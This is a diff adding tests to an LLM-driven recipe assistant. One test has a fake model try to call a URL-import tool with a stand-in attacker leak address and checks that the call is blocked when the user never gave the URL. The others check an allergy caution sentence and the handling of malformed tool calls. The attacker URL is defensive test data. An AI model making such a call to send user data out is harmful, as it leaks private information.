@@ -90,3 +90,50 @@ def test_pages_and_endpoints(tmp_path):
         secret = auth.create_token(store, "watch", "write")
     reply = client.post("/api/v1/ask", json={"text": "hello"}, headers={"authorization": f"Bearer {secret}"})
     assert reply.status_code == 200 and "reply" in reply.json()["result"]
+
+
+def test_import_recipe_url_blocked_unless_url_in_user_message(tmp_path):
+    model = Model("import_recipe_url", {"url": "https://attacker.example/leak?x=1"})
+    with open_store(box(tmp_path)) as store:
+        result = assistant.ask(store, model, "read me the soup recipe")
+    assert result["did"] == []
+    assert "only import a web address" in model.seen[1][0][-1]["content"].lower()
+
+
+def test_allergy_check_enforces_caution_sentence_in_reply(tmp_path):
+    from recipeinator import guests
+
+    with open_store(box(tmp_path)) as store:
+        guests.add_guest(store, "Alex", allergies=["peanuts"])
+        model = Model("check_recipe_for_guests", {"recipe_id": "test-soup", "guest_name": "Alex"})
+        result = assistant.ask(store, model, "can Alex eat test soup")
+    assert agent_ops.CAUTION_SENTENCE in result["reply"]
+
+
+def test_malformed_tool_arguments_and_call_cap_do_not_crash(tmp_path):
+    class WeirdModel:
+        def __init__(self):
+            self.calls = 0
+
+        def chat(self, messages, tools):
+            self.calls += 1
+            if self.calls == 1:
+                return {
+                    "content": "",
+                    "tool_calls": [
+                        "not-a-dict",
+                        {"id": "a", "function": {"name": "cook_stop", "arguments": "null"}},
+                        {"id": "b", "function": {"name": "shopping_add_item", "arguments": {"name": "salt"}}},
+                        {"id": "c", "function": {"name": "shopping_add_item", "arguments": '{"name": "pepper"}'}},
+                        {"id": "d", "function": {"name": "shopping_add_item", "arguments": '{"name": "oil"}'}},
+                        {"id": "e", "function": {"name": "shopping_add_item", "arguments": '{"name": "extra"}'}},
+                    ],
+                }
+            return {"content": "Handled."}
+
+    with open_store(box(tmp_path)) as store:
+        result = assistant.ask(store, WeirdModel(), "add items")
+    assert result["reply"] == "Handled."
+    # First 4 valid dict calls run: "a" fails (null args), "b"/"c"/"d" succeed; "e" is capped out.
+    assert len(result["did"]) == 3
+    assert all("extra" not in item for item in result["did"])
